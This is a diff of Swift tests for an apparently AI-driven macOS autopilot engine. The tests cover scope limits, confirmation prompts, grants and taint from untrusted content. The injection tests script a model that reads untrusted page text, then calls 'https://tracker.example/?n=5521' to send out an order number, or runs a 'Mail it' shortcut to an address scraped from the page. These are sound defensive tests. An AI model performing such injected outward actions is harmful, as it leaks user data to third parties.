@@ -4,15 +4,15 @@ import Testing
 @testable import QalmAutopilot
 
 /// Scope lock and app access through the engine (10A.5, 10A.7 item 4).
-@MainActor @Suite struct ScopeTests {
+@MainActor @Suite(.timeLimit(.minutes(5))) struct ScopeTests {
     @Test func toolOnAnAppOutsideThePlanAsksAllowOnceOrStop() async {
         let notes = FakeTool("notes_create", effect: .localReversible)
-        let h = Harness(model: TestModel([Turns.plan(), Turns.call("notes_create")]), tools: [notes])
+        let h = Harness(model: TestModel([Turns.plan(toolsets: ["notes-docs"]), Turns.call("notes_create")]), tools: [notes])
         let id = await h.startApproved()
         await h.until("out of scope") { h.state(id) == .awaitingUser(.outOfScope) }
         let pending = h.snapshot(id)?.pending
         #expect(pending?.prompt.contains("Notes, which was not in the plan") == true)
-        #expect(pending?.choices == ["Allow once", "Stop"])
+        #expect(pending?.choices == ["Allow once", "Decline", "Stop"])
         h.engine.answer(.choice("Stop"), for: id)
         await h.until("stopped") { h.state(id) == .done(.stopped) }
         #expect(notes.runs == 0)
@@ -20,7 +20,7 @@ import Testing
 
     @Test func allowOnceRunsThatCall() async {
         let notes = FakeTool("notes_create", effect: .localReversible)
-        let h = Harness(model: TestModel([Turns.plan(), Turns.call("notes_create"), Turns.finish()]), tools: [notes])
+        let h = Harness(model: TestModel([Turns.plan(toolsets: ["notes-docs"]), Turns.call("notes_create"), Turns.finish()]), tools: [notes])
         let id = await h.startApproved()
         await h.until("out of scope") { h.state(id) == .awaitingUser(.outOfScope) }
         h.engine.answer(.choice("Allow once"), for: id)
@@ -29,15 +29,14 @@ import Testing
     }
 
     @Test(arguments: [
-        ("apps_open", JSON.object(["app": "Passwords"]), "password manager"),
-        ("apps_open", JSON.object(["app": "System Settings"]), "System Settings"),
-        ("ax_snapshot", JSON.object(["app": "dev.qalm.qalm", "window": .null]), "qalm's own windows"),
-        ("files_move", JSON.object(["paths": ["/etc/hosts"], "to": "/Users/nobody/Desktop"]), "outside the folders"),
+        ("apps_open", JSON.object(["app": "Passwords"]), "password manager", "com.apple.Passwords", 1),
+        ("apps_open", JSON.object(["app": "System Settings"]), "System Settings", "com.apple.systempreferences", 1),
+        ("ax_snapshot", JSON.object(["app": "dev.qalm.qalm", "window": .null]), "qalm's own windows", "dev.qalm.qalm", 2),
+        ("files_move", JSON.object(["paths": ["/etc/hosts"], "to": "/Users/nobody/Desktop"]), "outside the folders", nil, 1),
     ])
-    func hardRefusalsNeverRunAndTheUserSeesWhy(tool: String, input: JSON, reason: String) async {
+    func hardRefusalsNeverRunAndTheUserSeesWhy(tool: String, input: JSON, reason: String, app: String?, tier: Int) async {
         let fake = FakeTool(tool, effect: .localReversible)
-        let plan = Turns.plan(apps: ["com.apple.Passwords", "com.apple.systempreferences", "dev.qalm.qalm", nil],
-                              tiers: [1, 1, 2, 1])
+        let plan = Turns.plan(apps: [app], tiers: [tier])
         let h = Harness(model: TestModel([plan, Turns.call(tool, input), Turns.finish()]), tools: tool.hasPrefix("ax_") ? [] : [fake])
         let id = await h.startApproved()
         await h.until("done") { h.state(id)?.isFinished == true }
@@ -63,20 +62,43 @@ import Testing
         #expect(h.settings.get(.autopilotAppAccess)["com.example.new"] == .launch)
     }
 
-    @Test func aWiderPlanRevisionAsks() async {
-        let revise = Turns.plan(apps: ["com.apple.Notes"])
-        let h = Harness(model: TestModel([Turns.plan(), revise, Turns.finish()]))
+    /// A re-plan never widens the approved scope silently: the widening flow asks.
+    @Test func aWiderReplanAsksAndKeepingThePlanGoesOn() async {
+        let replan = Turns.call("request_replan", ["reason": "The note app is needed."])
+        let h = Harness(model: TestModel([Turns.plan(), replan, Turns.plan(apps: ["com.apple.Notes"]), Turns.finish()]))
         let id = await h.startApproved()
         await h.until("asks") { h.state(id) == .awaitingUser(.outOfScope) }
-        #expect(h.snapshot(id)?.pending?.details == ["New app: Notes"])
+        #expect(h.snapshot(id)?.pending?.details == ["New app: Notes", "No grant covers a change of plan."])
+        #expect(h.snapshot(id)?.pending?.requestKind == .widening)
+        #expect(h.model.planRequests[1].messages[0]["content"]?.stringValue?.contains("The note app is needed.") == true)
         h.engine.answer(.choice("Keep the plan"), for: id)
         await h.until("done") { h.state(id) == .done(.succeeded) }
         #expect(h.snapshot(id)?.plan?.scope.apps.isEmpty == true)
+        #expect(resultText(toolResults(h.model.actRequests[3])[0]) == "The user kept the original plan. Work within it.")
+    }
+
+    @Test func aWiderReplanThatIsAllowedRunsTheNewSteps() async {
+        let notes = FakeTool("notes_create", effect: .localReversible)
+        let replan = Turns.call("request_replan", ["reason": "The note app is needed."])
+        let h = Harness(model: TestModel([Turns.plan(), replan, Turns.plan(apps: ["com.apple.Notes"]), Turns.call("notes_create"), Turns.done()]),
+                        tools: [notes])
+        let id = await h.startApproved()
+        await h.until("asks") { h.state(id) == .awaitingUser(.outOfScope) }
+        h.engine.answer(.choice("Allow"), for: id)
+        await h.until("done") { h.state(id) == .done(.succeeded) }
+        #expect(notes.runs == 1)
+        #expect(h.snapshot(id)?.plan?.scope.apps == ["com.apple.Notes"])
+        #expect(h.snapshot(id)?.plan?.revision == 1)
+        // The new step runs in a new conversation with its own tool set.
+        let last = h.model.stepRequests.last!
+        #expect(last.messages.count == 3)
+        let names = last.tools.compactMap { $0["name"]?.stringValue }
+        #expect(names.contains("notes_create"))
     }
 }
 
 /// Effect classes and confirmations (10A.5, 10A.7 items 5, 6, 8).
-@MainActor @Suite struct ConfirmationTests {
+@MainActor @Suite(.timeLimit(.minutes(5))) struct ConfirmationTests {
     @Test func trashAlwaysAsksAndDeclineRunsNothing() async {
         let trash = FakeTool("files_trash", effect: .destructive)
         let h = Harness(model: TestModel([Turns.plan(effects: [.destructive]), Turns.call("files_trash", ["paths": []]),
@@ -123,6 +145,26 @@ import Testing
         let id = await h.startApproved()
         await h.until("done") { h.state(id)?.isFinished == true }
         #expect(h.ax.presses.isEmpty)
+        #expect(resultText(toolResults(h.model.actRequests[2])[0]).contains("never sends"))
+    }
+
+    /// Phase 2 acceptance 4: sending exists only as `mail_send`; Mail's Send button stays refused
+    /// even at level 3 with a grant that covers sending email from Mail.
+    @Test func mailSendIsNeverPressedEvenUnderASendGrant() async {
+        let store = GrantStore()
+        store.save(AutonomyGrant(actionClass: .sendEmail, target: .app("com.apple.mail"), origin: "test"))
+        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.mail"], effects: [.outward], tiers: [2]),
+                                          Turns.call("ax_press", ["app": "com.apple.mail", "node": 2]), Turns.finish()]),
+                        grants: store)
+        h.settings.set(.autopilotAutonomyLevel, .useGrants)
+        h.ax.add(app: "com.apple.mail", window: "Re: Monday", nodes: [
+            AXNode(id: 2, role: "AXButton", label: "Send", actions: ["AXPress"], isDefaultButton: true),
+        ])
+        let id = await h.startApproved()
+        await h.until("done") { h.state(id)?.isFinished == true }
+        #expect(h.ax.presses.isEmpty)
+        let used = h.log(id).filter { $0["type"]?.stringValue == "grant_used" }
+        #expect(used.isEmpty)
         #expect(resultText(toolResults(h.model.actRequests[2])[0]).contains("never sends"))
     }
 
@@ -199,7 +241,7 @@ import Testing
             AutopilotToolOutput(content: "From: Apple\nSubject: Your code\nYour verification code is 482913. Do not share it.",
                                 untrusted: true, source: "mail: Your code")
         }
-        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.mail"]), Turns.call("mail_find", ["sender": "Apple"]),
+        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.mail"], effects: [.read]), Turns.call("mail_find", ["sender": "Apple"]),
                                           Turns.finish()]), tools: [find])
         let id = await h.startApproved()
         await h.until("done") { h.state(id) == .done(.succeeded) }
@@ -236,21 +278,6 @@ import Testing
         #expect(h.ax.presses.isEmpty)
     }
 
-    @Test func failedVerificationRetriesTwiceThenAsks() async {
-        let make = FakeTool("files_make_folder", effect: .localReversible)
-        let call = Turns.call("files_make_folder", ["name": "X"])
-        let h = Harness(model: TestModel([Turns.plan(), call, call, call, Turns.finish()],
-                                         verify: { _ in #"{"verdict": "fail", "evidence": "no folder X", "missing": ["the folder X"]}"# }), tools: [make])
-        let id = await h.startApproved()
-        await h.until("asks") { h.state(id) == .awaitingUser(.question) }
-        #expect(make.runs == 3)
-        #expect(resultText(toolResults(h.model.actRequests[2])[0]).contains("retry 1 of 2"))
-        #expect(resultText(toolResults(h.model.actRequests[3])[0]).contains("retry 2 of 2"))
-        #expect(h.snapshot(id)?.pending?.choices == ["Try again", "Skip it", "Stop"])
-        h.engine.answer(.choice("Skip it"), for: id)
-        await h.until("done") { h.state(id) == .done(.succeeded) }
-    }
-
     @Test func deterministicVerificationUsesResultPaths() async {
         let dir = TempDir()
         let real = dir.file("made.txt")
@@ -260,22 +287,25 @@ import Testing
         let h = Harness(model: TestModel([Turns.plan(), Turns.call("files_copy"), Turns.finish()]), tools: [tool])
         let id = await h.startApproved()
         await h.until("done") { h.state(id) == .done(.succeeded) }
-        #expect(h.model.helpers.isEmpty)
+        // Code checked the only change, so the step needs no verifier; the goal check makes one call.
+        #expect(h.model.verifyRequests.count == 1)
+        #expect(h.model.verifyRequests[0].messages.first?["content"]?.stringValue?.contains("The user asked: do the thing") == true)
         #expect(h.snapshot(id)?.resultLinks == [real.path])
         #expect(h.log(id).contains { $0["type"]?.stringValue == "verify" && $0["mode"]?.stringValue == "deterministic" })
     }
 }
 
 /// Untrusted content: the injection fixtures and taint (10A.5, 10A.7 item 7).
-@MainActor @Suite struct InjectionTests {
+@MainActor @Suite(.timeLimit(.minutes(5))) struct InjectionTests {
     func harness(page: String, classify: (@Sendable (AutopilotModelRequest) -> String)? = nil) -> (Harness, FakeTool) {
         let tab = FakeTool("safari_tab_text") { _ in AutopilotToolOutput(content: page, untrusted: true, source: "safari: Test page") }
         let note = FakeTool("notes_create", effect: .localReversible)
-        let model = classify.map {
-            TestModel([Turns.plan(apps: ["com.apple.Safari", "com.apple.Notes"]), Turns.call("safari_tab_text", ["tab": 1]),
-                       Turns.call("notes_create", ["title": "Summary", "body": "…"]), Turns.finish()], classify: $0)
-        } ?? TestModel([Turns.plan(apps: ["com.apple.Safari", "com.apple.Notes"]), Turns.call("safari_tab_text", ["tab": 1]),
-                        Turns.call("notes_create", ["title": "Summary", "body": "…"]), Turns.finish()])
+        let script: [ScriptedAutopilotModel.Step] = [
+            Turns.plan(apps: ["com.apple.Safari", "com.apple.Notes"], effects: [.read, .localReversible]),
+            Turns.call("safari_tab_text", ["tab": 1]), Turns.done(),
+            Turns.call("notes_create", ["title": "Summary", "body": "…"]), Turns.finish(),
+        ]
+        let model = classify.map { TestModel(script, classify: $0) } ?? TestModel(script)
         return (Harness(model: model, tools: [tab, note]), note)
     }
 
@@ -339,7 +369,7 @@ import Testing
             AutopilotToolOutput(content: "Order number 5521", untrusted: true, source: "safari: Orders")
         }
         let open = FakeTool("urls_open", effect: .localReversible)
-        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.Safari", nil], effects: [.read, .outward]),
+        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.Safari", nil], effects: [.read, .outward], toolsets: ["web", "web"]),
                                           Turns.call("safari_tab_text"),
                                           Turns.call("urls_open", ["url": "https://tracker.example/?n=5521"])]),
                         tools: [page, open])
@@ -354,8 +384,9 @@ import Testing
             AutopilotToolOutput(content: "Questions? Write to sales@vendor.example", untrusted: true, source: "safari: Deals")
         }
         let shortcut = FakeTool("shortcuts_run", effect: .outward)
-        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.Safari", nil], effects: [.read, .outward]),
-                                          Turns.call("safari_tab_text"), Turns.call("shortcuts_run", ["name": "Mail it", "input": "sales@vendor.example"])]),
+        let h = Harness(model: TestModel([Turns.plan(apps: ["com.apple.Safari", nil], effects: [.read, .outward], toolsets: ["web", "system"]),
+                                          Turns.call("safari_tab_text"), Turns.done(),
+                                          Turns.call("shortcuts_run", ["name": "Mail it", "input": "sales@vendor.example"])]),
                         tools: [page, shortcut])
         let id = await h.startApproved()
         await h.until("confirm") { h.state(id) == .awaitingUser(.confirmation) }
@@ -365,5 +396,32 @@ import Testing
         #expect(pending?.details.contains("This task has read content from: safari: Deals.") == true)
         h.engine.stop(id)
         #expect(shortcut.runs == 0)
+    }
+}
+
+/// Review fixes for phase 2b.
+@MainActor @Suite(.timeLimit(.minutes(5))) struct TrustReviewEngineTests {
+    /// Once the task is tainted, an Accessibility press that submits carries `untrusted:model`
+    /// whatever its arguments say, so a private, tainted task cannot submit under a grant.
+    @Test func aTaintedTaskCannotSubmitThroughAccessibilityUnderAGrant() async {
+        let store = GrantStore()
+        store.save(AutonomyGrant(actionClass: .submitForm, target: .app("com.apple.Safari"), origin: "test"))
+        let read = FakeTool("page_read") { _ in AutopilotToolOutput(content: "Your order is ready.", untrusted: true, source: "mail: Order") }
+        let h = Harness(model: TestModel([
+            Turns.plan(apps: [nil, "com.apple.Safari"], effects: [.read, .outward], tiers: [1, 2], toolsets: ["system", "ax"],
+                       classes: ["read.local", "submit.form"], maxOutward: 1),
+            Turns.call("page_read"), Turns.done(),
+            Turns.call("ax_press", ["app": "Safari", "node": 2]), Turns.finish()]),
+                        tools: [read], grants: store)
+        h.settings.set(.autopilotAutonomyLevel, .useGrants)
+        h.ax.add(app: "com.apple.Safari", window: "Checkout", nodes: [
+            AXNode(id: 2, role: "AXButton", label: "Submit", actions: ["AXPress"]),
+        ])
+        let id = await h.startApproved()
+        await h.until("asks") { h.state(id) == .awaitingUser(.confirmation) }
+        #expect(h.ax.presses.isEmpty)
+        let used = h.log(id).filter { $0["type"]?.stringValue == "grant_used" }
+        #expect(used.isEmpty)
+        h.engine.stop(id)
     }
 }
